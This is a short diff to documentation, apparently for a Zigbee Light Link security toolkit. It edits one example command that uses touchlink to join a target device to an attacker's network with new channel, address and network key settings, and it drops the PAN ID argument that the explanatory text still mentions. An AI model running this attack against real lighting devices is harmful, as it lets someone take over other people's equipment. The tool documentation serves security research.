@@ -16,7 +16,7 @@ _Please note that this attack requires knowledge of the ZLL Master Key. Please p
 
 To join the target device to the attackers network, please run following command:
 
-`z3sec_touchlink --sdr -c all join --target EE:EE:28:0D:55:F1:98:1E --channel_new 25 --addr_new 0x1234 --pan_id_new 0xABCD --network_key A0A1A2A3A4A5A6A7A8A9AAABACADAEAF`
+`z3sec_touchlink --sdr -c all join --target EE:EE:28:0D:55:F1:98:1E --channel_new 25 --addr_new 0x1234 --network_key A0A1A2A3A4A5A6A7A8A9AAABACADAEAF`
 
 This command scans for the target on all channels, and if a device was found, joins the device (now referred to as address `0x1234`) to the network with PAN ID `0xABCD` on channel 25 and sets the network key to `0xA0A1A2A3A4A5A6A7A8A9AAABACADAEAF`. The new configuration (channel, 16-bit PAN ID, 16-bit device address, 128-bit network key) can be set to any arbitrary value.
 
